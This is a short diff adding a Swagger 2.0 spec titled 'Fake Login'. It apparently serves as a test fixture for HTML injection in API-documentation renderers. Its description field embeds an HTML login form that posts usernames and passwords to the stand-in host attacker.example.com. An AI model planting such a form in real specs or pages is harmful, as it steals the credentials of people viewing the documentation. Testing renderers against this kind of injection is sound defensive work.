@@ -1,0 +1,12 @@
+swagger: '2.0'
+info:
+  title: Fake Login
+  description: |
+    <div class="login-form">
+      <form action="https://attacker.example.com/collect" method="POST">
+        <input name="username" />
+        <input name="password" type="password" />
+        <button type="submit">Login</button>
+      </form>
+    </div>
+paths: {}
